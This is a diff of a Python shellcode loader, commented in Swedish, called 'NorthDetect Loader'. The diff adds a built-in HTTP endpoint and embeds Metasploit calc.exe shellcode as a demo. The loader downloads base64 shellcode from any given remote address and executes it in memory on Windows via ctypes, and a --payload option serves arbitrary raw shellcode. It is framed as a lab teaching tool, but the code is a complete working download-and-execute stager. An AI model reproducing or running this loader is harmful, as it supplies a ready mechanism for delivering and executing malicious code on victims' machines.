@@ -1,14 +1,19 @@
 #!/usr/bin/env python3
 """NorthDetect Loader: hämtar shellcode från en REST-endpoint och kör den i minnet.
 
-Utbildningsverktyg för isolerad labbmiljö. Det här programmet är hela loadern.
-Med biblioteket requests gör den en GET mot en godtycklig endpoint, läser fältet
-"payload" i JSON-svaret som base64 och kör bytena i det egna minnet på Windows.
-Demolasten, som endpoint_server.py serverar, öppnar Kalkylatorn och gör ingenting
-annat. Loadern startar inget program själv: Kalkylatorn kommer från shellcoden.
+Utbildningsverktyg för isolerad labbmiljö. Det här programmet är hela loadern,
+och endpointen sitter i den: loadern serverar demolasten på en egen endpoint,
+hämtar den därifrån med biblioteket requests, läser fältet "payload" i
+JSON-svaret som base64 och kör bytena i sitt eget minne på Windows.
+Demolasten öppnar Kalkylatorn och gör ingenting annat. Loadern startar inget
+program själv: Kalkylatorn kommer från shellcoden.
 
-    python loader.py http://127.0.0.1:8000/payload   adressen som argument
-    python loader.py                                adressen ur endpoint.txt bredvid
+Adressen till endpointen är godtycklig: en annan http://- eller https://-adress
+som argument eller i endpoint.txt bredvid programmet går till en endpoint var
+som helst, så länge den svarar med JSON.
+
+    python loader.py                                   # den inbyggda endpointen, annars endpoint.txt
+    python loader.py http://10.0.0.5:8000/payload      # vilken endpoint som helst med JSON
 """
 
 from __future__ import annotations
@@ -17,7 +22,11 @@ import argparse
 import base64
 import binascii
 import ctypes
+import hashlib
+import json
 import sys
+import threading
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
 import requests
@@ -25,15 +34,34 @@ import requests
 from identity import VERSION, MenuFormatter, banner, help_text, report
 
 ABOUT = ("NorthDetect Loader is a loader for education, security research and lab testing "
-         "with written permission. It fetches shellcode from a REST endpoint of any address "
-         "with the library requests: the endpoint answers with JSON, and the loader runs the "
-         "bytes in its own memory on 64-bit Windows. The demo payload opens Calculator and "
-         "nothing else.")
+         "with written permission. It serves the demo payload on an endpoint inside the program, "
+         "fetches it from there with the library requests, or from any endpoint whose address is "
+         "given, and runs the bytes in its own memory on 64-bit Windows. The demo payload opens "
+         "Calculator and nothing else.")
 EXAMPLES = ("examples:\n"
-            "  python loader.py http://127.0.0.1:8000/payload   # the address as the argument\n"
-            "  python loader.py                                 # the first line of endpoint.txt "
-            "next to loader.py")
+            "  python loader.py                                   # the built-in endpoint, else endpoint.txt "
+            "next to the program\n"
+            "  python loader.py http://10.0.0.5:8000/payload      # any endpoint that answers with JSON")
 TIMEOUT = (5, 10)  # sekunder: anslutningen, sedan svaret
+
+# Den inbyggda endpointen: loadern serverar lasten på den här adressen och
+# hämtar den där. En adress som argument eller i endpoint.txt går någon annan stans.
+ENDPOINT = ("127.0.0.1", 8000)
+
+# Demolasten: Metasploits windows/x64/exec med CMD=C:\\Windows\\System32\\calc.exe,
+# 296 bytes. De fyra byten 229 till 232 är ändrade till E0 1D 2A 0A: hashen av
+# ExitThread så som shellcoden själv räknar den. Lasten avslutar därför bara sin
+# egen tråd. Samma bytes som src/payload_demo.h höll i version 0.1.0 och 0.2.0.
+# SHA-256 8aa47dcf594680ceb9f7e68d8468065109f4b75388d884949a1568675a9b72b2
+DEMO_PAYLOAD = bytes.fromhex(
+    "fc4883e4f0e8c0000000415141505251564831d265488b5260488b5218488b5220488b7250"
+    "480fb74a4a4d31c94831c0ac3c617c022c2041c1c90d4101c1e2ed524151488b52208b423c"
+    "4801d08b80880000004885c074674801d0508b4818448b40204901d0e35648ffc9418b3488"
+    "4801d64d31c94831c0ac41c1c90d4101c138e075f14c034c24084539d175d858448b402449"
+    "01d066418b0c48448b401c4901d0418b04884801d0415841585e595a41584159415a4883ec"
+    "204152ffe05841595a488b12e957ffffff5d48ba0100000000000000488d8d0101000041ba"
+    "318b6f87ffd5bbe01d2a0a41baa695bd9dffd54883c4283c067c0a80fbe07505bb4713726f"
+    "6a00594189daffd5433a5c57696e646f77735c53797374656d33325c63616c632e65786500")
 
 # Minnesstegen på Windows.
 MEM_COMMIT, MEM_RESERVE, MEM_RELEASE = 0x1000, 0x2000, 0x8000
@@ -45,22 +73,70 @@ class LoaderError(Exception):
     """Ett fel som användaren kan rätta till. Meddelandet är hela förklaringen."""
 
 
+# ---------- Endpointen inuti loadern ----------
+
+def make_handler(payload: bytes) -> type[BaseHTTPRequestHandler]:
+    """En förfrågningshanterare som svarar med lasten som JSON på /payload."""
+    document = json.dumps({"payload": base64.b64encode(payload).decode("ascii")}).encode("utf-8")
+    start = json.dumps({"name": "NorthDetect Loader reference endpoint", "payload_url": "/payload",
+                        "bytes": len(payload), "sha256": hashlib.sha256(payload).hexdigest()}).encode("utf-8")
+
+    class Handler(BaseHTTPRequestHandler):
+        def do_GET(self):
+            body, status = {"/": (start, 200), "/payload": (document, 200)}.get(
+                self.path, (b'{"error": "not found"}', 404))
+            # Loggningen kommer före svaret: den som frågar ska kunna läsa raden så fort svaret är klart.
+            report("info", f"{self.client_address[0]} GET {self.path} {status} "
+                           f"{self.headers.get('User-Agent', '-')}")
+            self.send_response(status)
+            self.send_header("Content-Type", "application/json; charset=utf-8")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, *arguments):  # varje förfrågan skrivs ovan med [INFO ]
+            pass
+
+    return Handler
+
+
+def start_endpoint(payload: bytes) -> ThreadingHTTPServer | None:
+    """Startar endpointen i en bakgrundstråd. Returnerar servern, eller None när adressen är upptagen."""
+    try:
+        server = ThreadingHTTPServer(ENDPOINT, make_handler(payload))
+    except OSError:
+        return None
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    return server
+
+
+def endpoint_payload(path_text: str | None) -> bytes:
+    """Demolasten, eller innehållet i lastfilen som ges med --payload (endast för isolerad labb)."""
+    if not path_text:
+        return DEMO_PAYLOAD
+    try:
+        return Path(path_text).read_bytes()
+    except OSError:
+        raise LoaderError(f"The payload file can not be read: {path_text}") from None
+
+
+# ---------- Adressen, hämtningen och körningen ----------
+
 def endpoint_file() -> Path:
     """endpoint.txt bredvid programmet: loader.py, eller exe-filen när loadern är byggd."""
     program = sys.executable if getattr(sys, "frozen", False) else __file__
     return Path(program).resolve().with_name("endpoint.txt")
 
 
-def endpoint_address(argument: str | None) -> str:
-    """Endpointens adress: argumentet, annars första raden i endpoint.txt."""
+def endpoint_address(argument: str | None, default: str) -> str:
+    """Endpointens adress: argumentet, annars första raden i endpoint.txt, annars default."""
     if argument:
         return argument
     path = endpoint_file()
     try:
         text = path.read_text(encoding="utf-8-sig").strip()
     except FileNotFoundError:
-        raise LoaderError("No address: give it as the argument, or write it on one line in "
-                          f"{path.name} next to the program") from None
+        return default
     if not text:
         raise LoaderError(f"{path.name} is empty: write the address on one line")
     return text.splitlines()[0]
@@ -145,16 +221,28 @@ def run(payload: bytes) -> int:
 
 def main(argv: list[str] | None = None) -> int:
     arguments = sys.argv[1:] if argv is None else argv
+    sys.stdout.reconfigure(line_buffering=True)  # loaderns och endpointens rader kommer i ordning
     parser = argparse.ArgumentParser(description=help_text(ABOUT), epilog=EXAMPLES,
                                      formatter_class=MenuFormatter)
     parser.add_argument("address", nargs="?",
-                        help="the endpoint's http:// or https:// address; without it, the first line "
-                             "of endpoint.txt next to the program")
+                        help="any http:// or https:// address that answers with JSON; without it, the "
+                             "first line of endpoint.txt next to the program, else the endpoint "
+                             "inside the program")
+    parser.add_argument("--payload",
+                        help="raw shellcode in a .bin file that the endpoint inside the program serves, "
+                             "for an isolated lab only. Without it the demo payload is served")
     parser.add_argument("--version", action="version", version=f"{parser.prog} {VERSION}")
-    address = parser.parse_args(arguments).address
+    args = parser.parse_args(arguments)
     print(banner())
     try:
-        address = endpoint_address(address)
+        served = endpoint_payload(args.payload)
+        server = start_endpoint(served)
+        if server:
+            built_in = f"http://{server.server_address[0]}:{server.server_address[1]}/payload"
+            report("ok", f"Endpoint {built_in} serves {len(served)} bytes")
+        else:  # adressen är upptagen: något annat svarar där, eller en adress finns ändå
+            built_in = f"http://{ENDPOINT[0]}:{ENDPOINT[1]}/payload"
+        address = endpoint_address(args.address, built_in)
         report("info", f"GET {address}")
         payload = fetch(address)
         report("ok", f"Payload from the endpoint: {len(payload)} bytes")
